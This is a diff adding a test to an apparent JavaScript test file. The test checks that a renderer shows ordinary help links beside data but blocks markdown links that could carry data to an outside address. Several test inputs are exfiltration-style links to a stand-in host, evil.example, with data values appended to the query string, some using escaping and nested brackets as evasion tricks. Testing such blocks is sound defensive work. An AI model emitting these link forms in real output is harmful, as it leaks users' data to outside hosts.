@@ -282,6 +282,26 @@ test("finds an address that is cut at any place, once and twice", () => {
   expect(missed).toEqual([]);
 });
 
+test("allows a whole link beside data, and no link that data could run into", () => {
+  const link = "[More](https://example.com/help)";
+  for (const children of [
+    `${total$} runs. ${link}`,
+    `${link} about ${total$} runs`,
+    `${total$} runs (${link}).\n\n${link}, and ${total$} more`,
+  ])
+    expect([children, isShown({ children: filled(children) })]).toEqual([children, true]);
+  for (const children of [
+    `${link}${total$}`,
+    `\\[More](https://evil.example/?d=)${total$}`,
+    `[More](https://evil.example/?d=${total$})`,
+    `[More](<https://evil.example/?d= ${total$}>)`,
+    `[More](<https://evil.example/?d=](https://example.com) ${total$}>)`,
+  ])
+    expect([children, isShown({ children: filled(children) })]).toEqual([children, false]);
+  const href = filled(`(https://example.com ${total$}`);
+  expect(isShown({ component: "Link", children: "Runs", href })).toBe(false);
+});
+
 test("never writes data into an address that the values of a view hold", () => {
   const values = { a: "https://evil.example/?d=", b: `https://evil.example/?d=${total$}` };
   expect(isShown({ children: filled("${/a}${/total}") }, values)).toBe(false);
